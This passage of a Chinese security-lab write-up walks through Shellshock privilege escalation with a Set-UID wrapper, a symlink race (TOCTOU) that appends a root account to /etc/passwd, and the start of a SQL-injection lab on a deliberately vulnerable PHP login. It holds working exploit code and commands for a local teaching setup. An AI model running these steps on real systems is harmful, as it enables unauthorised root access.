+<p>直接执行上面的命令并不会有任何输出，这是由于Shell通过<code>PATH</code>环境变量搜索可执行文件。当前搜索结果指向<code>/bin/bash</code>，所以直接输入<code>bash</code>就会启动4.3.11，而不是正在运行的<code>Bash4.0</code>，无法触发漏洞。解决方法是指定<code>Bash4.0</code>的安装路径，并使用<code>--noprofile --norc</code>跳过启动配置文件</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">/opt/bash-4.0/bin/bash --noprofile --norc
+</span></span></code></pre></td></tr></table>
+</div>
+</div></blockquote>
+<img src="3.png" style="width: 100%;" />
+<p>可以看到输出了<code>hacked</code>。这个漏洞的原理是<code>bash</code>解析函数定义后，没有停止继续解析后面的内容，然后将特殊字符串解析成了命令并直接执行</p>
+<h3 id="获得提权shell">获得提权shell
+</h3><p>接下来利用这个漏洞提权，获得具有<code>root</code>权限的Shell。编写<code>vul.c</code>，准备Set-UID程序</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span><span class="lnt">7
+</span><span class="lnt">8
+</span><span class="lnt">9
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-c" data-lang="c"><span class="line"><span class="cl"><span class="cp">#include</span> <span class="cpf">&lt;unistd.h&gt;</span><span class="cp">
+</span></span></span><span class="line"><span class="cl"><span class="cp">#include</span> <span class="cpf">&lt;stdio.h&gt;</span><span class="cp">
+</span></span></span><span class="line"><span class="cl"><span class="cp">#include</span> <span class="cpf">&lt;stdlib.h&gt;</span><span class="cp">
+</span></span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="kt">int</span> <span class="nf">main</span><span class="p">(){</span>
+</span></span><span class="line"><span class="cl">    <span class="nf">setuid</span><span class="p">(</span><span class="nf">geteuid</span><span class="p">());</span>
+</span></span><span class="line"><span class="cl">    <span class="nf">system</span><span class="p">(</span><span class="s">&#34;/bin/sh -l&#34;</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="mi">0</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><blockquote>
+<p><code>setuid(geteuid())</code>是因为<code>vul.c</code>在<code>setuid</code>后，<code>euid</code>和<code>suid</code>是<code>root</code>，如果Bash启动时发现<code>ruid</code>和<code>euid</code>不一致可能会降权，因此通过这一句将<code>ruid</code>设置为<code>euid</code>的值也就是<code>root</code></p>
+</blockquote>
+<p>编译并设置Set-UID权限</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">gcc vul.c -o vul
+</span></span><span class="line"><span class="cl">sudo chown root vul
+</span></span><span class="line"><span class="cl">sudo chmod <span class="m">4755</span> vul
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>设置函数环境变量并执行程序</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="nb">export</span> <span class="nv">foo</span><span class="o">=</span><span class="s1">&#39;() { echo &#34;hello&#34;; }; /bin/sh;&#39;</span>
+</span></span><span class="line"><span class="cl">./vul
+</span></span><span class="line"><span class="cl">id
+</span></span></code></pre></td></tr></table>
+</div>
+</div><img src="4.png" style="width: 100%;" />
+<p>结果中的<code>root</code>身份来自启动Bash的Set-UID程序。Shellshock使Bash执行了本不该执行的内容，然后<code>system(&quot;/bin/sh -l&quot;)</code>启动了一个shell，它被shellshock攻击后直接解析 <code>/bin/sh;</code>，又启动了一个继承<code>root</code>身份的Shell</p>
+<h2 id="竞态条件漏洞">竞态条件漏洞
+</h2><blockquote>
+<p>当程序的结果取决于无法保证的操作顺序时，就会出现竞态条件。特权程序按调用者的权限检查目标，通过后再以自身权限访问同一路径。如果路径在两步之间指向了另一个对象，程序沿用的仍是原对象的检查结果，实际访问的却可能是调用者无权访问的对象</p>
+</blockquote>
+<h3 id="漏洞程序">漏洞程序
+</h3><p>编写漏洞程序<code>vulp.c</code></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-c" data-lang="c"><span class="line"><span class="cl"><span class="cp">#include</span> <span class="cpf">&lt;unistd.h&gt;</span><span class="cp">
+</span></span></span><span class="line"><span class="cl"><span class="cp">#include</span> <span class="cpf">&lt;stdio.h&gt;</span><span class="cp">
+</span></span></span><span class="line"><span class="cl"><span class="cp">#include</span> <span class="cpf">&lt;string.h&gt;</span><span class="cp">
+</span></span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="kt">int</span> <span class="nf">main</span><span class="p">(){</span>
+</span></span><span class="line"><span class="cl">    <span class="kt">char</span> <span class="o">*</span><span class="n">fn</span> <span class="o">=</span> <span class="s">&#34;/tmp/XYZ&#34;</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl">    <span class="kt">char</span> <span class="n">buffer</span><span class="p">[</span><span class="mi">60</span><span class="p">];</span>
+</span></span><span class="line"><span class="cl">    <span class="n">FILE</span> <span class="o">*</span><span class="n">fp</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">    <span class="nf">scanf</span><span class="p">(</span><span class="s">&#34;%50s&#34;</span><span class="p">,</span> <span class="n">buffer</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">    <span class="k">if</span><span class="p">(</span><span class="o">!</span><span class="nf">access</span><span class="p">(</span><span class="n">fn</span><span class="p">,</span> <span class="n">W_OK</span><span class="p">)){</span>
+</span></span><span class="line"><span class="cl">        <span class="n">fp</span> <span class="o">=</span> <span class="nf">fopen</span><span class="p">(</span><span class="n">fn</span><span class="p">,</span> <span class="s">&#34;a+&#34;</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">        <span class="nf">fwrite</span><span class="p">(</span><span class="s">&#34;</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="kt">char</span><span class="p">),</span> <span class="mi">1</span><span class="p">,</span> <span class="n">fp</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">        <span class="nf">fwrite</span><span class="p">(</span><span class="n">buffer</span><span class="p">,</span> <span class="k">sizeof</span><span class="p">(</span><span class="kt">char</span><span class="p">),</span> <span class="nf">strlen</span><span class="p">(</span><span class="n">buffer</span><span class="p">),</span> <span class="n">fp</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">        <span class="nf">fclose</span><span class="p">(</span><span class="n">fp</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">    <span class="p">}</span>
+</span></span><span class="line"><span class="cl">    <span class="k">else</span>
+</span></span><span class="line"><span class="cl">        <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;No permisson </span><span class="se">\n</span><span class="s">&#34;</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="mi">0</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>程序使用<code>/tmp/XYZ</code>作为目标文件路径，通过<code>scanf()</code>接收用户输入。随后使用<code>access()</code>检查是否有写入权限，如果检查通过，就调用<code>fopen()</code>打开文件，并将输入内容追加到文件末尾</p>
+<p>其中存在漏洞的是这两句：</p>
+<ul>
+<li><code>access(fn, W_OK)</code>：检查当前用户是否具有文件写入权限</li>
+<li><code>fopen(fn, &quot;a+&quot;)</code>：打开文件，以追加模式写入数据</li>
+</ul>
+<p>问题在于这两个操作之间存在时间间隔。程序检查文件时和真正打开文件时，<code>/tmp/XYZ</code>可能已经指向了不同的目标</p>
+<p>编译程序并设置Set-UID权限</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">gcc vulp.c -o vulp
+</span></span><span class="line"><span class="cl">sudo chown root vulp
+</span></span><span class="line"><span class="cl">sudo chmod <span class="m">4755</span> vulp
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>符号链接保护开启后，内核可能拒绝高权限进程跟随共享临时目录中其他用户的链接，从而导致实验无法进行。因此关闭Ubuntu的符号链接保护</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">sudo sysctl -w fs.protected_symlinks<span class="o">=</span><span class="m">0</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h3 id="攻击准备">攻击准备
+</h3><p>实验目标是利用竞态条件修改<code>/etc/passwd</code>，向其中追加一个具有<code>root</code>权限的用户记录。Linux系统通过<code>/etc/passwd</code>保存用户账户信息，每一行代表一个用户，字段之间使用冒号分隔</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-text" data-lang="text"><span class="line"><span class="cl">用户名:密码:UID:GID:用户描述:主目录:登录Shell
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>其中<code>UID</code>决定用户身份。<code>UID</code>为0的用户就是<code>root</code>，<code>GID</code>用来标识用户所属的主组。因此只要能向文件中添加一条<code>UID</code>和<code>GID</code>均为0的用户记录，就可以创建一个具有<code>root</code>权限的账户。新建<code>passwd_input</code>文件，将下面的字符串写入</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-text" data-lang="text"><span class="line"><span class="cl">test:U6aMy0wojraho:0:0:test:/root:/bin/bash
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>编写攻击程序<code>attack_process.c</code>，它不断删除旧符号链接，再创建指向不同文件的新链接</p>
+<ul>
+<li><code>/dev/null</code>：Linux的空设备，普通用户具有写入权限，写入的数据会被直接丢弃</li>
+<li><code>/etc/passwd</code>：真正需要修改的文件，普通用户没有写入权限</li>
+</ul>
+<p>如果当<code>access()</code>检查时，链接刚好指向<code>/dev/null</code>，<code>fopen()</code>执行时，再指向<code>/etc/passwd</code>，便实现了越权写入</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-c" data-lang="c"><span class="line"><span class="cl"><span class="cp">#include</span> <span class="cpf">&lt;unistd.h&gt;</span><span class="cp">
+</span></span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="kt">int</span> <span class="nf">main</span><span class="p">(){</span>
+</span></span><span class="line"><span class="cl">    <span class="k">while</span><span class="p">(</span><span class="mi">1</span><span class="p">){</span>
+</span></span><span class="line"><span class="cl">        <span class="nf">unlink</span><span class="p">(</span><span class="s">&#34;/tmp/XYZ&#34;</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">        <span class="nf">symlink</span><span class="p">(</span><span class="s">&#34;/dev/null&#34;</span><span class="p">,</span> <span class="s">&#34;/tmp/XYZ&#34;</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">        <span class="nf">usleep</span><span class="p">(</span><span class="mi">1000</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">        <span class="nf">unlink</span><span class="p">(</span><span class="s">&#34;/tmp/XYZ&#34;</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">        <span class="nf">symlink</span><span class="p">(</span><span class="s">&#34;/etc/passwd&#34;</span><span class="p">,</span> <span class="s">&#34;/tmp/XYZ&#34;</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">        <span class="nf">usleep</span><span class="p">(</span><span class="mi">1000</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">    <span class="p">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="mi">0</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>编写<code>target_process.sh</code>，持续检查文件是否被更改。如果没有，就持续尝试将<code>passwd_input</code>中记录的用户信息传给<code>/etc/passwd</code></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="cp">#!/bin/bash
+</span></span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nv">CHECK_FILE</span><span class="o">=</span><span class="s2">&#34;ls -l /etc/passwd&#34;</span>
+</span></span><span class="line"><span class="cl"><span class="nv">old</span><span class="o">=</span><span class="k">$(</span><span class="nv">$CHECK_FILE</span><span class="k">)</span>
+</span></span><span class="line"><span class="cl"><span class="nv">new</span><span class="o">=</span><span class="k">$(</span><span class="nv">$CHECK_FILE</span><span class="k">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">while</span> <span class="o">[</span> <span class="s2">&#34;</span><span class="nv">$old</span><span class="s2">&#34;</span> <span class="o">==</span> <span class="s2">&#34;</span><span class="nv">$new</span><span class="s2">&#34;</span> <span class="o">]</span>
+</span></span><span class="line"><span class="cl"><span class="k">do</span>
+</span></span><span class="line"><span class="cl">    ./vulp &lt; passwd_input
+</span></span><span class="line"><span class="cl">    <span class="nv">new</span><span class="o">=</span><span class="k">$(</span><span class="nv">$CHECK_FILE</span><span class="k">)</span>
+</span></span><span class="line"><span class="cl"><span class="k">done</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nb">echo</span> <span class="s2">&#34;STOP... The passwd file has been changed&#34;</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h3 id="攻击过程">攻击过程
+</h3><p>编译并运行攻击程序</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">gcc attack_process.c -o attack_process
+</span></span><span class="line"><span class="cl">./attack_process
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>另开一个终端运行目标脚本</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">bash target_process.sh
+</span></span></code></pre></td></tr></table>
+</div>
+</div><img src="10.png" style="width: 70%;" />
+<p>此时两个脚本并发运行，攻击程序不断替换符号链接，目标脚本则反复执行漏洞程序，循环几次后命中条件，显示文件被修改</p>
+<p>查看<code>/etc/passwd</code>并尝试切换到新账户</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">cat /etc/passwd
+</span></span><span class="line"><span class="cl">su - <span class="nb">test</span>
+</span></span><span class="line"><span class="cl">id
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>可以发现已经成功获得了<code>root</code>权限</p>
+<img src="11.png" style="width: 100%;" />
+<h2 id="sql注入漏洞">SQL注入漏洞
+</h2><h3 id="准备">准备
+</h3><p>首先配置好phpEnv，然后打开<a class="link" href="http://localhost/phpmyadmin/"  target="_blank" rel="noopener"
+    >phpMyAdmin</a>，用户名和密码都是<code>root</code>，进行登录</p>
+<img src="12.png" style="width: 60%;" />
+<p>新建<code>empmanage</code>数据库</p>
+<img src="18.png" style="width: 100%;" />
+<p>导入实验数据，成功后数据库中会出现<code>admin</code>和<code>emp</code></p>
+<img src="19.png" style="width: 100%;" />
+<p>访问<code>http://localhost:8080/Web/login01.php</code>来到登录界面</p>
+<h3 id="代码分析">代码分析
+</h3><p><code>login01.php</code>是登录界面的前端</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span><span class="lnt">31
+</span><span class="lnt">32
+</span><span class="lnt">33
+</span><span class="lnt">34
+</span><span class="lnt">35
+</span><span class="lnt">36
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-php" data-lang="php"><span class="line"><span class="cl"><span class="o">&lt;?</span><span class="nx">php</span>
+</span></span><span class="line"><span class="cl"><span class="k">declare</span><span class="p">(</span><span class="nx">strict_types</span><span class="o">=</span><span class="mi">1</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl"><span class="nx">header</span><span class="p">(</span><span class="s1">&#39;Content-Type: text/html; charset=utf-8&#39;</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl"><span class="cp">?&gt;</span><span class="err">
+</span></span></span><span class="line"><span class="cl"><span class="err">&lt;!DOCTYPE html&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">&lt;html lang=&#34;zh-CN&#34;&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">&lt;head&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">    &lt;meta charset=&#34;utf-8&#34;&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">    &lt;title&gt;用户登录&lt;/title&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">&lt;/head&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">&lt;body&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">&lt;h2&gt;用户登录&lt;/h2&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">
+</span></span></span><span class="line"><span class="cl"><span class="err">&lt;img src=&#34;./蒙娜丽莎.jpg&#34; alt=&#34;蒙娜丽莎&#34; width=&#34;200&#34;&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">
+</span></span></span><span class="line"><span class="cl"><span class="err">&lt;form action=&#34;loginpro01.php&#34; method=&#34;post&#34;&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">    &lt;table border=&#34;1&#34; cellspacing=&#34;0&#34; cellpadding=&#34;5&#34;&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">        &lt;tr&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">            &lt;td&gt;用户ID：&lt;/td&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">            &lt;td&gt;&lt;input type=&#34;text&#34; name=&#34;adminId&#34; required&gt;&lt;/td&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">        &lt;/tr&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">        &lt;tr&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">            &lt;td&gt;密 码：&lt;/td&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">            &lt;td&gt;&lt;input type=&#34;password&#34; name=&#34;password&#34; required&gt;&lt;/td&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">        &lt;/tr&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">        &lt;tr&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">            &lt;td colspan=&#34;2&#34; align=&#34;center&#34;&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">                &lt;input type=&#34;submit&#34; value=&#34;登录&#34;&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">                &lt;input type=&#34;reset&#34; value=&#34;重置&#34;&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">            &lt;/td&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">        &lt;/tr&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">    &lt;/table&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">&lt;/form&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">
+</span></span></span><span class="line"><span class="cl"><span class="err">&lt;/body&gt;
+</span></span></span><span class="line"><span class="cl"><span class="err">&lt;/html&gt;
+</span></span></span></code></pre></td></tr></table>
+</div>
+</div><p><code>loginpro01.php</code>接收用户传入的用户名与密码，登录成功的条件是<code>mysqli_num_rows($res) &gt; 0</code>，也就是查询结果至少有一条记录。但它并没有进行合法性验证，而且没有进行格式化就直接拼接进sql语句，这也就给了sql注入的空间</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span><span class="lnt">31
+</span><span class="lnt">32
+</span><span class="lnt">33
+</span><span class="lnt">34
+</span><span class="lnt">35
+</span><span class="lnt">36
+</span><span class="lnt">37
+</span><span class="lnt">38
+</span><span class="lnt">39
+</span><span class="lnt">40
+</span><span class="lnt">41
+</span><span class="lnt">42
+</span><span class="lnt">43
+</span><span class="lnt">44
+</span><span class="lnt">45
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-php" data-lang="php"><span class="line"><span class="cl"><span class="o">&lt;?</span><span class="nx">php</span>
+</span></span><span class="line"><span class="cl"><span class="c1">// 设置页面编码
+</span></span></span><span class="line"><span class="cl"><span class="nx">header</span><span class="p">(</span><span class="s2">&#34;Content-type: text/html; charset=utf-8&#34;</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1">// 1. 接收用户数据
+</span></span></span><span class="line"><span class="cl"><span class="nv">$id</span> <span class="o">=</span> <span class="nv">$_POST</span><span class="p">[</span><span class="s1">&#39;adminId&#39;</span><span class="p">]</span> <span class="o">??</span> <span class="s1">&#39;&#39;</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl"><span class="nv">$password</span> <span class="o">=</span> <span class="nv">$_POST</span><span class="p">[</span><span class="s1">&#39;password&#39;</span><span class="p">]</span> <span class="o">??</span> <span class="s1">&#39;&#39;</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1">// 2. 连接数据库
+</span></span></span><span class="line"><span class="cl"><span class="nv">$conn</span> <span class="o">=</span> <span class="nx">mysqli_connect</span><span class="p">(</span><span class="s2">&#34;localhost&#34;</span><span class="p">,</span> <span class="s2">&#34;root&#34;</span><span class="p">,</span> <span class="s2">&#34;root&#34;</span><span class="p">,</span> <span class="s2">&#34;empmanage&#34;</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1">// 检查连接是否成功
+</span></span></span><span class="line"><span class="cl"><span class="k">if</span> <span class="p">(</span><span class="o">!</span><span class="nv">$conn</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">    <span class="k">die</span><span class="p">(</span><span class="s2">&#34;连接失败: &#34;</span> <span class="o">.</span> <span class="nx">mysqli_connect_error</span><span class="p">());</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1">// 3. 设置操作编码
+</span></span></span><span class="line"><span class="cl"><span class="nx">mysqli_set_charset</span><span class="p">(</span><span class="nv">$conn</span><span class="p">,</span> <span class="s2">&#34;utf8&#34;</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1">// 4. 查询验证
+</span></span></span><span class="line"><span class="cl"><span class="nv">$sql</span> <span class="o">=</span> <span class="s2">&#34;select * from admin where id=&#39;&#34;</span> <span class="o">.</span> <span class="nv">$id</span> <span class="o">.</span> <span class="s2">&#34;&#39; and password=&#39;&#34;</span> <span class="o">.</span> <span class="nx">md5</span><span class="p">(</span><span class="nv">$password</span><span class="p">)</span> <span class="o">.</span> <span class="s2">&#34;&#39;&#34;</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1">// 输出 SQL 语句
+</span></span></span><span class="line"><span class="cl"><span class="k">echo</span> <span class="s2">&#34;执行的SQL语句: &lt;b&gt;&#34;</span> <span class="o">.</span> <span class="nx">htmlspecialchars</span><span class="p">(</span><span class="nv">$sql</span><span class="p">)</span> <span class="o">.</span> <span class="s2">&#34;&lt;/b&gt;&lt;br/&gt;&lt;hr/&gt;&#34;</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nv">$res</span> <span class="o">=</span> <span class="nx">mysqli_query</span><span class="p">(</span><span class="nv">$conn</span><span class="p">,</span> <span class="nv">$sql</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">if</span> <span class="p">(</span><span class="o">!</span><span class="nv">$res</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">    <span class="c1">// 如果 SQL 语法错误，输出数据库报错信息
+</span></span></span><span class="line"><span class="cl">    <span class="k">echo</span> <span class="s2">&#34;查询错误: &#34;</span> <span class="o">.</span> <span class="nx">mysqli_error</span><span class="p">(</span><span class="nv">$conn</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span> <span class="k">else</span> <span class="p">{</span>
